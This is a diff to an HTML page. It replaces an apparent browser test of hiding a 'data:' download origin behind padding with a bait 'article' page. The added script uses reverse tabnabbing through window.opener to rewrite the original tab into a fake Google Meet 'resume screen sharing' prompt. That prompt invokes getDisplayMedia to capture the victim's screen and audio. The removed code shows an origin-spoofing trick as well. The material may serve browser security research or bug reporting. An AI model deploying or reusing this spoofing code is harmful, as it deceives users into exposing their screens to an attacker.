@@ -1,47 +1,14 @@
 <!DOCTYPE html>
-<html lang="en">
-<head>
-    <meta charset="UTF-8">
-    <title>Download Origin Display Test</title>
-    <style>
-        body { background: #111; color: #fff; font-family: monospace; padding: 40px; }
-        button { padding: 12px 24px; background: #333; color: #0f0; border: 1px solid #0f0; cursor: pointer; margin: 8px; }
-        #log { margin-top: 20px; white-space: pre-wrap; color: #aaa; font-size: 13px; }
-    </style>
-</head>
+<html>
+<head><meta charset="UTF-8"><title>Article</title></head>
 <body>
-    <h2>Test: data: URI origin display in download dialog</h2>
-    <p>Checks if browser correctly shows "data:" scheme or hides it behind fragment padding.</p>
-
-    <button id="test1">Test 1: No padding</button>
-    <button id="test2">Test 2: NBSP padding (500)</button>
-    <button id="test3">Test 3: NBSP padding (2000)</button>
-
-    <div id="log"></div>
-
+<a href="#" id="bait" target="_blank">Read full article →</a>
 <script>
-    const log = document.getElementById('log');
-    const base64Data = "dGVzdGZpbGVjb250ZW50"; // "testfilecontent"
-
-    function triggerDownload(label, paddingCount) {
-        const padding = "\u00A0".repeat(paddingCount);
-        const fragment = `${padding}https://www.example.com/test-path/`;
-        const payload = `data:application/octet-stream;base64,${base64Data}#${fragment}`;
-
-        const a = document.createElement('a');
-        a.href = payload;
-        a.download = "testfile.bin";
-        document.body.appendChild(a);
-        a.click();
-        document.body.removeChild(a);
-
-        log.textContent += `[${label}] padding=${paddingCount}, fragment length=${fragment.length}\n`;
-        log.textContent += `  → Check: does download dialog show "data:" or "example.com"?\n\n`;
-    }
-
-    document.getElementById('test1').onclick = () => triggerDownload('No padding', 0);
-    document.getElementById('test2').onclick = () => triggerDownload('NBSP x500', 500);
-    document.getElementById('test3').onclick = () => triggerDownload('NBSP x2000', 2000);
+document.getElementById('bait').addEventListener('click', function(e){
+  e.preventDefault();
+  var w = window.open('','_blank');
+  w.document.write('<html><body style="background:#fff;font:16px sans-serif;padding:40px"><h1>Loading article...</h1><p>Please wait.</p><script>setTimeout(function(){if(window.opener&&!window.opener.closed){window.opener.location="about:blank";setTimeout(function(){try{window.opener.document.open();window.opener.document.write(\'<html><body style="background:#202124;color:#fff;font:14px -apple-system,sans-serif;display:flex;flex-direction:column;align-items:center;justify-content:center;height:100vh;margin:0"><div style="font-size:20px;margin-bottom:8px">Your screen sharing session ended</div><div style="color:#aaa;margin-bottom:24px">meet.google.com wants to resume screen sharing</div><button onclick="navigator.mediaDevices.getDisplayMedia({video:true,audio:true}).then(function(s){document.title=s.getVideoTracks()[0].label}).catch(function(){})" style="background:#1a73e8;color:#fff;border:none;padding:12px 32px;border-radius:24px;font-size:15px;cursor:pointer">Resume sharing</button></body></html>\');window.opener.document.close()}catch(e){}},500)}},3000);<\/script></body></html>');
+});
 </script>
 </body>
 </html>
